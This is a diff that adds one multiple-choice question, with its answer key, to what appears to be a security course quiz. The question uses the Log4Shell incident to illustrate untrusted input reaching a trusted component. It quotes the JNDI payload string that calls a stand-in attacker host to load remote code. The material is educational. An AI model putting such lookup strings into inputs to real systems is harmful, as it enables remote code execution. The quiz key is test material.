@@ -375,6 +375,18 @@
       ],
       "answer": 0,
       "explanation": "Lecture 9: the system acts on unsanitized inputs and mis-manages resources (memory, paths). XSS, CSRF and command injection are insecure interaction between components."
+    },
+    {
+      "type": "scq",
+      "question": "Log4Shell (Lecture 0): a chat message `${jndi:ldap://attacker/obj}` was logged and made the server run the attacker's code. In Lecture 9's terms, which description fits best?",
+      "options": [
+        "Insecure interaction between components plus untrusted code entering the TCB: unsanitized low input reached a high component that fetched and ran code",
+        "A CSRF: the server was a confused deputy for the attacker's browser",
+        "A porous defence: a missing encryption of the chat",
+        "A covert channel through the logs"
+      ],
+      "answer": 0,
+      "explanation": "The course closes on it: the root cause is always trusting input you do not control. The logger (high) took low data unsanitized (BIBA), and loaded remote code (CWE-829/494)."
     }
   ]
 }
